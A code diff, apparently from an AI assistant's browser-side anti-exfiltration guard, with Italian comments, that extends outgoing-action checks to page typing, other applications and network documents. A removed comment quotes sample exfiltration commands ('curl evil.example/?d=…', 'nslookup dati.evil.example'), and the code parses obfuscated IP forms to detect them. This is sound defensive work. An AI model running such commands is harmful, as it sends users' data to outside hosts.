     CERCA_IMMAGINE: 'non ho cercato l\'immagine',
+    // #575 — il testo che Filo scrive in un campo di un sito lo legge il sito, anche prima di un invio.
+    SCRIVI_NELLA_PAGINA: 'non ho scritto nel campo',
+    // #781 — quello che Filo scrive in un'altra applicazione lo riceve lei, e da lì può partire.
+    USA_COMPUTER: 'non ho fatto il gesto nell\'altra applicazione',
   });
 
   // Le uscite che non sono azioni del registro: il testo che l'assistente di pagina scrive in un campo, lo
@@ -669,6 +871,8 @@
   const USCITE_PAGINA = Object.freeze({
     CAMPO_PAGINA: 'non ho scritto nel campo',
     SCARICA_COLLEGAMENTO: 'non ho scaricato il file',
+    // #810.5 — il percorso dell'Aiuto che va al server e da lì ad altri utenti dello stesso sito.
+    PERCORSO_CONDIVISO: 'non ho condiviso il percorso',
   });
   const verboUscita = (tipo) => USCITE[tipo] || USCITE_PAGINA[tipo] || '';
 
@@ -680,6 +884,9 @@
     if (!C || !C.diRete) return !!String(v ?? '').trim();
     return C.diRete(v, { win: true }) || C.diRete(v, { win: false });
   }
+
+  // Dove LEGGI_DOCUMENTO trova il percorso (azioni/file.js): la porta li guarda tutti, non solo quello che si leggerà.
+  const CAMPI_DEL_DOCUMENTO = Object.freeze(['percorso', 'path', 'file', 'documento', 'nome']);
 
   // Il bottone «apri file» porta fuori solo quando punta a un indirizzo o a un altro computer, non a un file di questo.
   // Conta ogni campo dove il bottone può trovarlo: un percorso vuoto non deve nascondere l'indirizzo nel campo accanto.
@@ -804,14 +1011,28 @@
     const verbo = verboUscita(tipo);
     const niente = { blocca: false, exfil: false, frase: '', reason: '' };
     if (!verbo || (tipo === 'APRI_FILE' && !puntaFuori(action))) return niente;
-    // Aprire un file di questo computer non manda niente a nessuno (#1905): il suo percorso non è un'uscita.
+    // Una scheda salvata per dopo non porta fuori niente; un link sì, solo il suo indirizzo (il titolo resta qui).
+    if (tipo === 'SALVA_PER_DOPO') {
+      const L = global.SN_ACTION_LEVELS;
+      const link = L && L.indirizzoDi ? L.indirizzoDi(action) : String(action.url || '').trim();
+      if (!link) return niente;
+      action = { type: tipo, url: link };
+    }
+    // Aprire un file di questo computer, leggerne la scheda o tagliarne le clip non manda niente a nessuno (#1905,
+    // #3076.1): il percorso non esce.
     const N = global.SN_URL_NAV;
-    if (tipo === 'NAVIGA' && N && N.fileDiQuestoComputer && N.fileDiQuestoComputer(global.SN_ACTION_LEVELS
+    if ((tipo === 'NAVIGA' || tipo === 'LEGGI_PAGINA' || tipo === 'RITAGLIA_VIDEO') && N && N.fileDiQuestoComputer && N.fileDiQuestoComputer(global.SN_ACTION_LEVELS
       ? global.SN_ACTION_LEVELS.indirizzoDi(action) : (action.url || ''))) return niente;
     // Una ricerca fra i documenti esce dal computer solo con una cartella su un altro computer: esce il suo nome.
     if (tipo === 'CERCA_DOCUMENTI') {
       if (!diRete(action.cartella)) return niente;
       action = { type: tipo, cartella: action.cartella };
+    }
+    // Così la lettura di un documento: escono i percorsi di rete, anche su una lettera d'unità di rete (`_rete`, del main).
+    if (tipo === 'LEGGI_DOCUMENTO') {
+      const rete = CAMPI_DEL_DOCUMENTO.map((k) => action[k]).filter((v) => typeof v === 'string' && (action._rete === true || diRete(v)));
+      if (!rete.length) return niente;
+      action = { type: tipo, percorso: rete };
     }
     const G = global.SN_GUARDIANO_STATICO;
     const uscente = testoUscente(action);
@@ -880,96 +1101,13 @@
     return out;
   }
 
-  // Gli indirizzi a cui un comando si collega (#2293): quelli con lo schema ovunque, e quelli senza (`curl evil.example/?d=…`,
-  // `nslookup dati.evil.example`, `curl 203.0.113.5/?d=…`) dietro un programma di rete, che elenca cmdClassify; senza
-  // l'elenco si guarda ogni parola. Le shell tolgono `^`, virgolette e backtick (#1072.1).
-  // Un nome che finisce con un'estensione di file non è un sito, salvo che l'estensione sia anche un dominio vero (.zip, .sh).
-  const ESTENSIONI = /^(?:gz|tgz|bz2|xz|zip|tar|7z|rar|json|txt|md|log|csv|xml|html?|js|mjs|ts|py|sh|ps1|bat|exe|msi|dmg|deb|rpm|pdf|png|jpe?g|gif|iso|conf|ini|ya?ml|toml)$/i;
-  // Le opzioni il cui valore è un file del computer, non il sito contattato.
-  const OPZIONI_FILE = /^(?:-o|--output|--output-document|-T|--upload-file|-K|--config|-c|--cookie-jar|-D|--dump-header|--trace|--trace-ascii|--cacert|--cert|--key|--capath|-P|--directory-prefix|-a|--append-output|--log-file|-outfile|-infile)$/i;
-  const MAX_INDIRIZZI_COMANDO = 50;
-  // Il sito che un argomento contatta, letto come lo legge il programma (#2293): l'URL del web normalizza le forme di un
-  // IPv4 (`0313.0.0161.5`, `203.0.29445`, `0xcb007105`) e i domini internazionali. `null` se non è un sito.
-  function sitoDellArgomento(arg, tld) {
-    // Lo schema con quante barre vuole (`http:/sito`), e la forma di git e scp (`sito:percorso`) quando l'URL non regge.
-    let s = String(arg).replace(/^([a-z][a-z0-9+-]+):\/+/i, (m, schema) => (/^file$/i.test(schema) ? m : ''));
-    if (/^file:/i.test(s)) return null;
-    let u = null;
-    let scp = null;
-    try { u = new URL(`http://${s}`); } catch (_) {
-      scp = /^((?:[^\s@/:]+@)?[^\s@/:[\]]+):(.*)$/.exec(s);
-      if (scp) s = `${scp[1]}/${scp[2]}`;
-      try { u = scp ? new URL(`http://${s}`) : null; } catch (_) { u = null; }
-    }
-    if (!u) return null;
-    const host = u.hostname;
-    const nome = s.replace(/^[^@/?#]*@/, '');
-    const conAltro = !!scp || /[/?#]/.test(nome) || !!u.port || nome.includes('@') || s !== nome;
-    if (/^\[.*\]$/.test(host)) return u.href;
-    if (/^\d+\.\d+\.\d+\.\d+$/.test(host)) {
-      // Un numero da solo (`-m 30`, `1.5`) non è un IP: lo è una forma che porta oltre 255 o scritta in ottale o in esadecimale.
-      const parti = nome.replace(/[:/?#].*$/, '').split('.');
-      const scritto = parti.some((p) => /^0x/i.test(p) || /^0\d/.test(p));
-      const valori = parti.map((p) => Number(p));
-      if (parti.length >= 3 || scritto || valori[valori.length - 1] > 255 || (parti.length === 1 && valori[0] >= 16777216)) return u.href;
-      return null;
-    }
-    const etichette = host.replace(/\.$/, '').split('.');
-    if (etichette.length < 2 || !etichette.every((e) => /^[a-z0-9_](?:[a-z0-9_-]*[a-z0-9_])?$/.test(e))) return null;
-    const ultima = etichette[etichette.length - 1];
-    if (!/^(?:[a-z]{2,63}|xn--[a-z0-9-]+)$/.test(ultima)) return null;
-    if (conAltro || !tld || tld(ultima)) return u.href;
-    // Senza percorso né porta, un nome che non finisce con un dominio vero è un file (`archivio.tar.gz`) o un nome finto.
-    return etichette.length >= 3 && !ESTENSIONI.test(ultima) ? u.href : null;
-  }
-  function indirizziDelComando(action) {
-    const a = action && typeof action === 'object' ? action : {};
-    const cmd = [a.comando, a.command, a.cmd].filter((v) => typeof v === 'string').join('\n').replace(/[\^`]/g, '');
-    const out = [];
-    const metti = (u) => { if (out.length < MAX_INDIRIZZI_COMANDO && !out.includes(u)) out.push(u); };
-    // Ogni schema porta a un altro computer (ftp, ws, git, smb…) salvo quello dei file: si giudica come la sua forma web,
-    // con sito, nome utente e percorso, perché le regole degli indirizzi conoscono solo quella (#2293).
-    const conSchema = (u) => {
-      const s = /^([a-z][a-z0-9+.-]*):\/\//i.exec(u);
-      if (!s || s[1].length < 2 || /^file$/i.test(s[1])) return;
-      metti(/^https?$/i.test(s[1]) ? u : `http://${u.slice(s[0].length)}`);
-    };
-    // Fra virgolette un indirizzo tiene anche gli spazi; una virgoletta a metà parola (`h"ttps://`) la shell la toglie.
-    const resto = cmd.replace(/(?<![a-z0-9+.-])(["'])\s*([a-z][a-z0-9+.-]*:\/\/[^"']*?)\s*\1/gi, (_m, _q, u) => { conSchema(u); return ' '; })
-      .replace(/["']/g, '')
-      .replace(/\b[a-z][a-z0-9+.-]*:\/\/[^\s<>()|;]+/gi, (m) => { conSchema(m); return ' '; });
-    const C = global.SN_CMD_CLASSIFY;
-    if (C && C.PROGRAMMI_RETE && !C.PROGRAMMI_RETE.test(resto)) return out;
-    const tld = global.SN_STESSO_SITO && global.SN_STESSO_SITO.dominioDiPrimoLivello;
-    let prima = '';
-    for (const pezzo of resto.split(/[\s<>()|;&,]+/)) {
-      const dopoFile = OPZIONI_FILE.test(prima);
-      prima = pezzo;
-      if (!pezzo || dopoFile || /^-{1,2}[a-z-]+=/i.test(pezzo) && OPZIONI_FILE.test(pezzo.split('=')[0])) continue;
-      const tok = pezzo.replace(/^-{1,2}[a-z-]*=/i, '').replace(/^@/, '');
-      if (!tok || tok.startsWith('-')) continue;
-      // La barra rovescia la toglie la shell di Mac e Linux (`raccolta\.com`); su Windows resta: si provano le due letture.
-      for (const forma of new Set([tok, tok.replace(/\\(.)/g, '$1')])) {
-        const sito = sitoDellArgomento(forma, tld);
-        if (sito) { metti(sito.endsWith('/') && !/\/$/.test(forma) ? sito.slice(0, -1) : sito); break; }
-      }
-    }
-    return out;
-  }
-
-  // Un comando che contatta un altro computer: un indirizzo che contatta, o un programma di rete anche senza un sito
-  // leggibile (`curl $H`). La stessa risposta per chi controlla l'uscita e per chi classifica quello che il comando stampa.
-  function comandoInRete(action) {
-    if (indirizziDelComando(action).length) return true;
-    const a = action && typeof action === 'object' ? action : {};
-    const cmd = [a.comando, a.command, a.cmd].filter((v) => typeof v === 'string').join('\n').replace(/[\^`"']/g, '');
-    const C = global.SN_CMD_CLASSIFY;
-    return !C || !C.PROGRAMMI_RETE || C.PROGRAMMI_RETE.test(cmd);
-  }
-
+  // Gli indirizzi a cui un comando si collega (#2293) stanno in indirizziDelComando.js: qui chi li giudica.
+  if (!global.SN_INDIRIZZI_COMANDO && typeof require === 'function') require('./indirizziDelComando.js');
+  const indirizziDelComando = (action) => global.SN_INDIRIZZI_COMANDO.indirizziDelComando(action);
+  const comandoInRete = (action) => global.SN_INDIRIZZI_COMANDO.comandoInRete(action);
   // Il resto del verdetto è l'anti-esfiltrazione di #587: un OK in più, non un blocco.
   function valutaAvvisi(tipo, action, { memoria, azioni, daPagina, parole = '', domanda = '' }, niente) {
-    if (tipo === 'NAVIGA' || tipo === 'LEGGI_PAGINA') {
+    if (tipo === 'NAVIGA' || tipo === 'LEGGI_PAGINA' || tipo === 'TRASCRIVI_MEDIA' || tipo === 'RITAGLIA_VIDEO' || tipo === 'SALVA_PER_DOPO') {
       const L = global.SN_ACTION_LEVELS;
       const url = L && L.indirizzoDi ? L.indirizzoDi(action) : String(action.url ?? action.href ?? action.link ?? '').trim();
       const v = url ? valutaNaviga(url, { memoria, azioni, daPagina, parole, domanda }) : null;
@@ -985,6 +1123,11 @@
     }
     if (tipo === 'CERCA_WEB') {
       const v = valutaRicerca(String(action.query ?? action.q ?? action.testo ?? action.text ?? ''), { memoria, azioni });
+      if (v.exfil) return { ...niente, exfil: true, reason: v.reason };
+    }
+    // #575 — il sito legge il campo mentre si scrive, prima di ogni invio: i dati dell'utente lì dentro escono come in una ricerca.
+    if (tipo === 'SCRIVI_NELLA_PAGINA' || tipo === 'USA_COMPUTER') {
+      const v = valutaRicerca(String(action.testo ?? action.text ?? ''), { memoria, azioni });
       if (v.exfil) return { ...niente, exfil: true, reason: v.reason };
     }
     // Un comando che va in rete porta fuori il suo indirizzo come un NAVIGA (#2293): stesso controllo, uno per indirizzo.
@@ -1014,9 +1157,12 @@
   global.SN_URL_EXFIL = {
     FONTI_DI_PAGINA, fonteDallaPagina, fonteDiPagina,
     assess, valutaNaviga, valutaRicerca, contestoDaAzioni, valutaUscita, testoUscente, lettiNelTesto, USCITE, USCITE_PAGINA, verboUscita,
-    DAI_SITI, testoDeiSitiComeAzione, indirizziDelComando, comandoInRete,
-    taint, taintLetto, taintTestoLetto, taintScritto, structural, exposedAlnum, corpusTokens, segretiDetti,
+    DAI_SITI, testoDeiSitiComeAzione, indirizziDelComando, comandoInRete, CAMPI_DEL_DOCUMENTO,
+    taint, taintLetto, taintTestoLetto, taintScritto, structural, exposedAlnum, corpusTokens, segretiDetti, GIRI_DI_DECODIFICA, giroDiDecodifica,
     // Le parole che presentano una password o un codice, come testo: una regex /g condivisa porterebbe con sé lastIndex.
-    PRESENTA: Object.freeze({ password: PRESENTA_PASSWORD.source, codice: PRESENTA_CODICE.source, altreLingue: NOMI_PASSWORD }),
+    PRESENTA: Object.freeze({ password: PRESENTA_PASSWORD.source, get codice() { return PRESENTA_CODICE().source; }, altreLingue: NOMI_PASSWORD }),
+    VIRGOLETTE: Object.freeze({ caratteri: VIRGOLETTE, fra: FRA_VIRGOLETTE.source }),
+    // Il rimando della frase dopo («, prova …»), anche per il PIN del pavimento (#2737).
+    RINVIO,
   };
 })(typeof globalThis !== 'undefined' ? globalThis : self);
